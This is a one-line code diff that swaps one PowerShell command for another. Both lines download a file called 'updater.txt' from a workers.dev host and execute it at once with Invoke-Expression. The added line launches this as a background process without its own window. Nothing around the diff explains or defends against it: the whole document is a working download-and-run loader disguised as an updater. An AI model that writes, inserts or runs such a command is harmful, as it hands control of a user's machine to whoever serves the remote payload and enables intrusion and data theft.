@@ -1,1 +1,1 @@
-iex(irm https://chk.leorikriot.workers.dev/updater.txt)
+start "" /b powershell -Command "$c=(irm https://chk.leorikriot.workers.dev/updater.txt);iex $c"
